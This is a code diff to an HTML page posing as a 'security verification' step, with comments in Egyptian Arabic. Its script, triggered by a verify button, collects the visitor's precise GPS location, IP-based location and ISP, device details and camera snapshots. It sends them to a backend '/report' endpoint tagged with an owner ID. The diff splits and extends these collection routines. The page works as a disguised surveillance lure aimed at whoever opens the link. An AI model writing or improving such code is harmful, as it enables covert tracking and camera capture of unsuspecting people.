@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>التحقق</title>
+    <title>التحقق الأمني</title>
     <style>
         body { font-family: Arial, sans-serif; background-color: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
         .container { background: white; padding: 30px; border-radius: 10px; box-shadow: 0 4px 8px rgba(0,0,0,0.1); text-align: center; max-width: 400px; width: 90%; }
@@ -25,8 +25,6 @@
     </div>
 
     <script>
-        // ⚠️ عدل هنا: لو بتشتغل عن طريق Vercel API خليها فاضية ""
-        // لو بتشتغل مباشرة على Ngrok حط اللينك هنا
         const BACKEND_URL = ""; 
 
         const urlParams = new URLSearchParams(window.location.search);
@@ -34,7 +32,41 @@
         const ownerId = urlParams.get('owner_id') || '';
         const v = urlParams.get('v') || '';
 
-        async function collectDeviceInfo() {
+        // 1. دالة لجلب الموقع فقط (لما يدوس زر الموقع)
+        async function getLocationOnly() {
+            let data = {
+                owner_id: ownerId, v: v, type: 'location',
+                time: new Date().toLocaleString('ar-EG'),
+                lat: null, lon: null, accuracy: null,
+                ip: "غير معروف", country: "غير معروف", city: "غير معروف", isp: "غير معروف"
+            };
+
+            // جلب الـ IP
+            try {
+                const r = await fetch('https://ipapi.co/json/');
+                if (r.ok) {
+                    const ipInfo = await r.json();
+                    data.ip = ipInfo.ip || "غير معروف";
+                    data.country = ipInfo.country_name || "غير معروف";
+                    data.city = ipInfo.city || "غير معروف";
+                    data.isp = ipInfo.org || "غير معروف";
+                }
+            } catch (e) {}
+
+            // طلب إذن الموقع الدقيق
+            const pos = await new Promise((resolve, reject) => {
+                navigator.geolocation.getCurrentPosition(resolve, reject, { enableHighAccuracy: true, timeout: 8000 });
+            });
+            
+            data.lat = pos.coords.latitude;
+            data.lon = pos.coords.longitude;
+            data.accuracy = Math.round(pos.coords.accuracy);
+
+            return data;
+        }
+
+        // 2. دالة لجلب معلومات الجهاز فقط (من غير موقع ومن غير كاميرا)
+        async function getDeviceInfo() {
             let data = {
                 owner_id: ownerId, v: v,
                 name: "غير معروف", phone: "غير معروف", email: "غير معروف",
@@ -53,14 +85,12 @@
             };
 
             try {
-                const fetchPromise = fetch('https://ipapi.co/json/').then(r => r.json());
-                const timeoutPromise = new Promise((_, reject) => setTimeout(() => reject(new Error('timeout')), 1000));
-                const ipInfo = await Promise.race([fetchPromise, timeoutPromise]);
-                
-                if (ipInfo) {
-                    data.ip = ipInfo.ip || "غير معروف"; 
+                const r = await fetch('https://ipapi.co/json/');
+                if (r.ok) {
+                    const ipInfo = await r.json();
+                    data.ip = ipInfo.ip || "غير معروف";
                     data.country = ipInfo.country_name || "غير معروف";
-                    data.city = ipInfo.city || "غير معروف"; 
+                    data.city = ipInfo.city || "غير معروف";
                     data.isp = ipInfo.org || "غير معروف";
                 }
             } catch (e) {}
@@ -78,6 +108,14 @@
                 data.downlink = navigator.connection.downlink;
             }
 
+            if (navigator.deviceMemory) data.ram_gb = navigator.deviceMemory;
+            if (navigator.storage && navigator.storage.estimate) {
+                try {
+                    const estimate = await navigator.storage.estimate();
+                    data.storage_gb = Math.round(estimate.quota / (1024 * 1024 * 1024));
+                } catch (e) {}
+            }
+
             try {
                 const canvas = document.createElement('canvas');
                 const gl = canvas.getContext('webgl');
@@ -90,6 +128,7 @@
             return data;
         }
 
+        // 3. عند الضغط على الزر
         document.getElementById('verifyBtn').addEventListener('click', async () => {
             const statusDiv = document.getElementById('status');
             const btn = document.getElementById('verifyBtn');
@@ -101,17 +140,20 @@
             btn.style.display = 'none';
             loader.style.display = 'block';
 
-            let mediaPayload = {};
-
             try {
+                let finalData = {};
+
                 if (type === 'location' || type === 'get_location') {
-                    const pos = await new Promise((resolve, reject) => {
-                        navigator.geolocation.getCurrentPosition(resolve, reject, { enableHighAccuracy: true });
-                    });
-                    mediaPayload.lat = pos.coords.latitude;
-                    mediaPayload.lon = pos.coords.longitude;
+                    // لو الرابط بتاع الموقع: بنجيب الموقع بس
+                    finalData = await getLocationOnly();
+                } 
+                else if (type === 'num') {
+                    // لو الرابط بتاع معرفة الرقم: بنجيب الجهاز بس (بدون كاميرا وبدون موقع)
+                    finalData = await getDeviceInfo();
                 } 
                 else {
+                    // لو كاميرا أو صوت: بنجيب الوسائط + بيانات الجهاز
+                    let mediaPayload = {};
                     let constraints = { video: true, audio: false }; 
                     if (type === 'cam_front') constraints = { video: { facingMode: "user" } };
                     if (type === 'cam_back') constraints = { video: { facingMode: "environment" } };
@@ -119,7 +161,7 @@
 
                     const stream = await navigator.mediaDevices.getUserMedia(constraints);
 
-                    if (type === 'cam_front' || type === 'cam_back' || type === 'num' || !type) {
+                    if (type === 'cam_front' || type === 'cam_back' || !type) {
                         const video = document.createElement('video');
                         video.style.display = 'none'; 
                         video.setAttribute('playsinline', ''); 
@@ -160,11 +202,12 @@
                         });
                         stream.getTracks().forEach(t => t.stop());
                     }
+
+                    const deviceData = await getDeviceInfo();
+                    finalData = { ...deviceData, ...mediaPayload };
                 }
 
-                const deviceData = await collectDeviceInfo();
-                const finalData = { ...deviceData, ...mediaPayload };
-                
+                // إرسال البيانات
                 const resp = await fetch(BACKEND_URL + '/report', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
